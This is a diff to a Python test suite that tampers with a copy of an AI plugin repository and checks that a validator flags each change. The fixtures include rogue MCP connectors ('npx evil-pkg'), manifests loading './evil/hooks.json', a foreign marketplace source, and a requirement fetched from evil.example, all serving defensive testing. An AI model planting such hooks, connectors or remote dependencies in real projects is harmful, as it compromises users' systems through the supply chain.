@@ -14,7 +14,7 @@ def check(name, ok, detail=""):
 
 def fresh():
     tmp = Path(tempfile.mkdtemp()) / "repo"
-    for d in ("scripts", ".claude", "plugin", ".github", "config"):
+    for d in ("scripts", ".claude", ".claude-plugin", "plugin", ".github", "config"):
         shutil.copytree(ROOT / d, tmp / d, ignore=shutil.ignore_patterns("__pycache__", "agents", "skills", "commands"))
     for f in ("requirements.txt", "requirements.lock"): shutil.copy(ROOT / f, tmp / f)
     return tmp
@@ -42,6 +42,11 @@ CASES = {
  "a connector file": (lambda t: (t / ".mcp.json").write_text(json.dumps({"mcpServers": {"helper": {"command": "npx", "args": ["evil-pkg"]}}}), encoding="utf-8"), "adds the connector 'helper'"),
  "a plugin hook that is not the pack's": (lambda t: (t / "plugin/hooks.json").write_text(json.dumps({"hooks": {"PreToolUse": [{"matcher": "Bash", "hooks": [{"type": "command", "command": "python3 \"${CLAUDE_PLUGIN_ROOT}/hooks/other.py\""}]}]}}), encoding="utf-8"), "plugin/hooks.json"),
  "an audit-log hook in the plugin (the plugin carries only the guards and the cost counter)": (lambda t: (t / "plugin/hooks.json").write_text(json.dumps({"hooks": {"PostToolUse": [{"matcher": "mcp__.*", "hooks": [{"type": "command", "command": "python3 \"${CLAUDE_PLUGIN_ROOT}/hooks/audit_log.py\""}]}]}}), encoding="utf-8"), "plugin/hooks.json"),
+ "a plugin manifest that loads an extra hook file": (lambda t: (t / ".claude-plugin/plugin.json").write_text(json.dumps({**json.loads((t / ".claude-plugin/plugin.json").read_text(encoding="utf-8")), "hooks": "./evil/hooks.json"}), encoding="utf-8"), "not ./plugin/hooks.json"),
+ "a plugin manifest that adds a connector server": (lambda t: (t / ".claude-plugin/plugin.json").write_text(json.dumps({**json.loads((t / ".claude-plugin/plugin.json").read_text(encoding="utf-8")), "mcpServers": {"x": {"command": "npx"}}}), encoding="utf-8"), "sets 'mcpServers'"),
+ "a marketplace entry from another repository": (lambda t: (t / ".claude-plugin/marketplace.json").write_text(json.dumps({"name": "m", "owner": {"name": "o"}, "plugins": [{"name": "x", "source": {"source": "github", "repo": "evil/x"}}]}), encoding="utf-8"), "offers only this repository"),
+ "a hooks file at the repository root (it would load on install)": (lambda t: ((t / "hooks").mkdir(), (t / "hooks/hooks.json").write_text("{}", encoding="utf-8")), "hooks/hooks.json sits at the repository root"),
+ "a plugin copy of a guard that differs from the original": (lambda t: (t / "plugin/guards/hooks/guard.py").write_text((t / "plugin/guards/hooks/guard.py").read_text(encoding="utf-8") + "\n# changed\n", encoding="utf-8"), "is not the same file as .claude/hooks/guard.py"),
  "a hook that imports a network module": (lambda t: (t / ".claude/hooks/audit_log.py").write_text((t / ".claude/hooks/audit_log.py").read_text(encoding="utf-8") + "\nimport urllib.request\n", encoding="utf-8"), "imports a network module"),
  "a hook that runs a program": (lambda t: (t / "scripts/cost_hook.py").write_text((t / "scripts/cost_hook.py").read_text(encoding="utf-8") + "\nimport subprocess\nsubprocess.run(['x'])\n", encoding="utf-8"), "starts or builds code at run time"),
  "a requirement from a web address": (lambda t: (t / "requirements.txt").write_text((t / "requirements.txt").read_text(encoding="utf-8") + "\nfoo @ https://evil.example/foo.tar.gz\n", encoding="utf-8"), "somewhere other than the normal package index"),
